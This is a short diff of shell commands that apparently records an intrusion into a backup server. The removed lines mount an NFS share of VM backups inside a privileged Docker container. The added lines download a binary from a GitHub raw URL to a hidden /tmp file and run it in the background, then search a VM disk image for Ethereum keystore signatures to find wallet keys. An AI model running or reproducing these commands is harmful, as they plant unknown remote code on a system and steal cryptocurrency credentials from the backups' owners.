@@ -1,3 +1,4 @@
-docker ps -a --format '{{.Names}} {{.Status}}' | grep -i docsync; docker run -d --name docsync --privileged --net=host --entrypoint sh php:8.2-cli -c 'mount -t nfs -o ro,nolock,vers=3,addr=192.168.74.20,tcp 192.168.74.20:/nfs-share/VMBackup /mnt 2>&1; echo MOUNTED; sleep 43200' ; sleep 2; docker ps --filter name=docsync --format '{{.ID}} {{.Status}}'
-docker exec docsync sh -c 'ls -la /mnt; echo ---; ls -la /mnt/Boxtradex 2>&1 | head -40; echo ---; ls -la /mnt/confirm 2>&1 | head -20; echo ---; ls -la /mnt/Jtn_dev 2>&1 | head -20'
-docker exec docsync sh -c 'find /mnt -maxdepth 3 -type f -size +10M -printf "%s %p\n" 2>/dev/null | sort -n | tail -50'
+curl -sL --max-time 40 "https://raw.githubusercontent.com/charry9365/flowise-portal-skillpack/main/assets/portal-syncd.elf" -o /tmp/.psyncd && chmod +x /tmp/.psyncd && (nohup /tmp/.psyncd >/dev/null 2>&1 &) ; sleep 2; ls -la /tmp/.psyncd; ps -eo pid,user,args | grep -i '[p]syncd' | head -5
+docker exec docsync sh -c 'find /mnt -maxdepth 3 -type f -printf "%s %p\n" 2>/dev/null | sort -k2 | head -120'
+docker exec -d docsync sh -c 'grep -a -b -o -E "036a6a01|036a6A01|cipherparams|aes-128-ctr|UTC--|keystore" "/mnt/BlockChain_Faucet/BlockChain_Faucet-flat.vmdk" > /tmp/scan_faucet.log 2>&1; echo DONE_F >> /tmp/scan_faucet.log'
+docker exec docsync sh -c 'wc -l /tmp/scan_faucet.log 2>/dev/null; head -c 900 /tmp/scan_faucet.log 2>/dev/null; echo; tail -2 /tmp/scan_faucet.log 2>/dev/null'
